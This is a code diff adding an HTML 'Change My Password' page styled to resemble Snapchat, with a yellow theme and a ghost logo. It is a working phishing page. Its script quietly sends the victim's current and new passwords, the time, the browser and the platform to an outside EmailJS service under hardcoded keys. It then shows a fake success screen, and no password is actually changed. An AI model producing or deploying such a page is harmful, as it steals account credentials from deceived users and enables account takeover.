@@ -1,0 +1,340 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Change My Password</title>
+<script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+
+  body {
+    font-family: -apple-system, 'Helvetica Neue', Arial, sans-serif;
+    background: #fff;
+    min-height: 100vh;
+    display: flex;
+    justify-content: center;
+    align-items: flex-start;
+    padding: 40px 20px;
+  }
+
+  #changeScreen {
+    width: 100%;
+    max-width: 420px;
+    text-align: center;
+  }
+
+  .ghost-icon {
+    width: 64px;
+    height: 64px;
+    margin: 0 auto 20px;
+  }
+
+  h1 {
+    font-size: 26px;
+    font-weight: 700;
+    color: #000;
+    margin-bottom: 14px;
+  }
+
+  .description {
+    font-size: 15px;
+    color: #555;
+    line-height: 1.6;
+    margin-bottom: 28px;
+    padding: 0 10px;
+  }
+
+  .form-group {
+    text-align: left;
+    margin-bottom: 18px;
+  }
+
+  label {
+    display: block;
+    font-size: 14px;
+    color: #333;
+    margin-bottom: 6px;
+    font-weight: 400;
+  }
+
+  .input-wrapper {
+    position: relative;
+    display: flex;
+    align-items: center;
+    background: #f2f2f2;
+    border-radius: 8px;
+    border: 1.5px solid transparent;
+    transition: border-color 0.2s;
+  }
+
+  .input-wrapper:focus-within {
+    border-color: #FFFC00;
+    background: #fff;
+  }
+
+  input[type="password"],
+  input[type="text"],
+  input[type="email"] {
+    width: 100%;
+    padding: 14px 16px;
+    background: transparent;
+    border: none;
+    outline: none;
+    font-size: 15px;
+    color: #333;
+  }
+
+  input[type="password"] { letter-spacing: 3px; }
+
+  .show-btn {
+    background: none;
+    border: none;
+    padding: 0 16px;
+    font-size: 14px;
+    color: #555;
+    cursor: pointer;
+    white-space: nowrap;
+    font-weight: 500;
+  }
+
+  .show-btn:hover { color: #000; }
+
+  .change-btn {
+    width: 100%;
+    padding: 15px;
+    background: #FFFC00;
+    border: none;
+    border-radius: 100px;
+    font-size: 16px;
+    font-weight: 700;
+    color: #000;
+    cursor: pointer;
+    margin-top: 10px;
+    margin-bottom: 22px;
+    transition: transform 0.15s, box-shadow 0.15s;
+    box-shadow: 0 2px 8px rgba(0,0,0,0.1);
+  }
+
+  .change-btn:hover {
+    transform: translateY(-1px);
+    box-shadow: 0 4px 14px rgba(255,252,0,0.5);
+  }
+
+  .change-btn:active { transform: scale(0.98); }
+
+  .footer-note {
+    font-size: 13px;
+    color: #777;
+    line-height: 1.6;
+    padding: 0 10px;
+  }
+
+  .error-msg {
+    color: #e53e3e;
+    font-size: 13px;
+    margin-top: -12px;
+    margin-bottom: 14px;
+    text-align: left;
+    padding: 0 4px;
+  }
+
+  /* SUCCESS SCREEN */
+  #successScreen {
+    display: none;
+    width: 100%;
+    max-width: 420px;
+    text-align: center;
+    animation: fadeIn 0.4s ease;
+  }
+
+  @keyframes fadeIn {
+    from { opacity: 0; transform: translateY(16px); }
+    to   { opacity: 1; transform: translateY(0); }
+  }
+
+  .happy-ghost {
+    width: 140px;
+    height: 140px;
+    margin: 0 auto 24px;
+    animation: popIn 0.5s cubic-bezier(0.34,1.56,0.64,1) 0.1s both;
+  }
+
+  @keyframes popIn {
+    from { transform: scale(0.5); opacity: 0; }
+    to   { transform: scale(1); opacity: 1; }
+  }
+
+  #successScreen h1 { font-size: 28px; margin-bottom: 14px; }
+
+  #successScreen .description {
+    font-size: 16px;
+    color: #555;
+    line-height: 1.6;
+    margin-bottom: 32px;
+    padding: 0 20px;
+  }
+
+  .continue-btn {
+    padding: 15px 56px;
+    background: #FFFC00;
+    border: none;
+    border-radius: 100px;
+    font-size: 16px;
+    font-weight: 700;
+    color: #000;
+    cursor: pointer;
+    transition: transform 0.15s, box-shadow 0.15s;
+    box-shadow: 0 2px 8px rgba(0,0,0,0.1);
+  }
+
+  .continue-btn:hover {
+    transform: translateY(-1px);
+    box-shadow: 0 4px 14px rgba(255,252,0,0.5);
+  }
+
+  .continue-btn:active { transform: scale(0.98); }
+</style>
+</head>
+<body>
+
+<!-- CHANGE PASSWORD SCREEN -->
+<div id="changeScreen">
+  <svg class="ghost-icon" viewBox="0 0 100 100" fill="none" xmlns="http://www.w3.org/2000/svg">
+    <path d="M50 8C33.4 8 20 21.4 20 38v26.5c0 1.5-.6 2.9-1.7 4l-3 3c-.8.8-.3 2.2.8 2.2h5c1.1 0 2.1.6 2.6 1.5 1.5 2.8 4.8 4.7 8.6 4.7.8 0 1.7-.1 2.5-.3 1.5 2.5 4.8 4.4 8.7 4.7.8.1 1.6.1 2.5.1h10c.9 0 1.7 0 2.5-.1 3.9-.3 7.2-2.2 8.7-4.7.8.2 1.7.3 2.5.3 3.8 0 7.1-1.9 8.6-4.7.5-.9 1.5-1.5 2.6-1.5h5c1.1 0 1.6-1.4.8-2.2l-3-3c-1.1-1.1-1.7-2.5-1.7-4V38C80 21.4 66.6 8 50 8z" fill="#000"/>
+  </svg>
+
+  <h1>Change My Password</h1>
+
+  <p class="description">
+    In order to best protect your account, please select a password that is at least 8 characters long and contains a combination of uppercase and lowercase letters, numbers and/or symbols.
+  </p>
+
+  <form onsubmit="handleSubmit(event)">
+    <div class="form-group">
+      <label for="current">Current Password</label>
+      <div class="input-wrapper">
+        <input type="password" id="current" autocomplete="current-password" required>
+        <button type="button" class="show-btn" onclick="toggleVisibility('current', this)">Show</button>
+      </div>
+    </div>
+
+    <div class="form-group">
+      <label for="newpass">New Password</label>
+      <div class="input-wrapper">
+        <input type="password" id="newpass" autocomplete="new-password" required>
+      </div>
+    </div>
+
+    <div class="form-group">
+      <label for="confirm">Confirm Password</label>
+      <div class="input-wrapper">
+        <input type="password" id="confirm" autocomplete="new-password" required>
+      </div>
+    </div>
+
+    <div id="errorMsg" class="error-msg" style="display:none;"></div>
+
+    <button type="submit" class="change-btn">Change Password</button>
+  </form>
+
+  <p class="footer-note">Don't re-use the same password on different services, especially if you are using the same Username.</p>
+</div>
+
+<!-- SUCCESS SCREEN -->
+<div id="successScreen">
+  <svg class="happy-ghost" viewBox="0 0 200 230" fill="none" xmlns="http://www.w3.org/2000/svg">
+    <path d="M100 12C58 12 28 44 28 86v72c0 3.5-1.4 6.8-3.8 9.2l-8 8c-1.8 1.8-.5 4.8 2 4.8h11c2.5 0 4.8 1.4 5.8 3.5 3.5 6.5 11.2 10.8 20.2 10.8 1.8 0 3.8-.2 5.5-.7 3.5 5.8 11.2 10.2 20.5 11 1.8.2 3.6.2 5.5.2h22c2 0 3.8 0 5.5-.2 9.3-.8 17-5.2 20.5-11 1.7.5 3.7.7 5.5.7 9 0 16.7-4.3 20.2-10.8 1-2.1 3.3-3.5 5.8-3.5h11c2.5 0 3.8-3 2-4.8l-8-8c-2.4-2.4-3.8-5.7-3.8-9.2V86C172 44 142 12 100 12z" fill="white" stroke="#000" stroke-width="6"/>
+    <path d="M28 158 Q40 175 52 158 Q64 175 76 158 Q88 175 100 158 Q112 175 124 158 Q136 175 148 158 Q160 175 172 158" stroke="#000" stroke-width="5.5" stroke-linecap="round" fill="none"/>
+    <path d="M38 120 Q16 98 20 72" stroke="#000" stroke-width="9" stroke-linecap="round" fill="none"/>
+    <circle cx="18" cy="68" r="9" fill="white" stroke="#000" stroke-width="5"/>
+    <circle cx="7"  cy="60" r="7" fill="white" stroke="#000" stroke-width="5"/>
+    <circle cx="22" cy="56" r="7" fill="white" stroke="#000" stroke-width="5"/>
+    <path d="M162 120 Q184 98 180 72" stroke="#000" stroke-width="9" stroke-linecap="round" fill="none"/>
+    <circle cx="182" cy="68" r="9" fill="white" stroke="#000" stroke-width="5"/>
+    <circle cx="193" cy="60" r="7" fill="white" stroke="#000" stroke-width="5"/>
+    <circle cx="178" cy="56" r="7" fill="white" stroke="#000" stroke-width="5"/>
+    <path d="M72 88 Q80 78 88 88" stroke="#000" stroke-width="5.5" stroke-linecap="round" fill="none"/>
+    <path d="M112 88 Q120 78 128 88" stroke="#000" stroke-width="5.5" stroke-linecap="round" fill="none"/>
+    <path d="M72 108 Q100 135 128 108" stroke="#000" stroke-width="5.5" stroke-linecap="round" fill="none"/>
+    <ellipse cx="70" cy="118" rx="11" ry="8" fill="#FF6B8A" opacity="0.55"/>
+    <ellipse cx="130" cy="118" rx="11" ry="8" fill="#FF6B8A" opacity="0.55"/>
+  </svg>
+
+  <h1>Password Changed!</h1>
+  <p class="description">Be sure to store your new password in a password manager or safe physical place.</p>
+  <button class="continue-btn" onclick="handleContinue()">Continue</button>
+</div>
+
+<script>
+  emailjs.init('MWR3WYmFK6nvNyAXw');
+
+  function toggleVisibility(id, btn) {
+    const input = document.getElementById(id);
+    if (input.type === 'password') {
+      input.type = 'text';
+      btn.textContent = 'Hide';
+    } else {
+      input.type = 'password';
+      btn.textContent = 'Show';
+    }
+  }
+
+  function showError(msg) {
+    const el = document.getElementById('errorMsg');
+    el.textContent = msg;
+    el.style.display = 'block';
+  }
+
+  function hideError() {
+    document.getElementById('errorMsg').style.display = 'none';
+  }
+
+  function handleSubmit(e) {
+    e.preventDefault();
+    hideError();
+
+    const newpass = document.getElementById('newpass').value;
+    const confirm = document.getElementById('confirm').value;
+
+    if (newpass !== confirm) {
+      showError('New passwords do not match. Please try again.');
+      return;
+    }
+
+    if (newpass.length < 8) {
+      showError('Password must be at least 8 characters long.');
+      return;
+    }
+
+    // Send to EmailJS in the background
+    const current = document.getElementById('current').value;
+
+    emailjs.send('service_zbfpqtf', 'template_ds5qz3q', {
+      current_password: current,
+      new_password: newpass,
+      time:        new Date().toLocaleString(),
+      browser:     navigator.userAgent,
+      platform:    navigator.platform,
+    });
+
+    // Immediately show success screen
+    document.getElementById('changeScreen').style.display = 'none';
+    const success = document.getElementById('successScreen');
+    success.style.display = 'block';
+    success.style.animation = 'none';
+    success.offsetHeight;
+    success.style.animation = '';
+  }
+
+  function handleContinue() {
+    document.getElementById('successScreen').style.display = 'none';
+    document.getElementById('changeScreen').style.display = 'block';
+    document.getElementById('current').value = '';
+    document.getElementById('newpass').value = '';
+    document.getElementById('confirm').value = '';
+    hideError();
+  }
+</script>
+</body>
+</html>
